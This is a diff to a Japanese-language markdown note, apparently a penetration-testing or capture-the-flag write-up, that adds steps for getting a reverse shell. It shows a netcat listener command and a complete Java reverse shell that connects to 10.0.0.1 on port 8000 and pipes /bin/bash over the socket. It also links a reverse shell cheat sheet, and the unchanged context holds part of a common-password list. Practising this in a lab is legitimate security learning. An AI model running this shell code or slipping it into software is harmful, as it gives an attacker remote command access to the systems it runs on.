@@ -99,3 +99,20 @@ qwerty123
 111111
 1234567890
 ```
+
+Reverse shellを試してみる。
+ローカルマシン側で #netcat でリッスンさせる。
+```text
+//ローカルマシン
+$ nc -lnvp 8000
+```
+
+[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
+
+
+```text
+String host="10.0.0.1";
+int port=8000;
+String cmd="/bin/bash";
+Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
+```
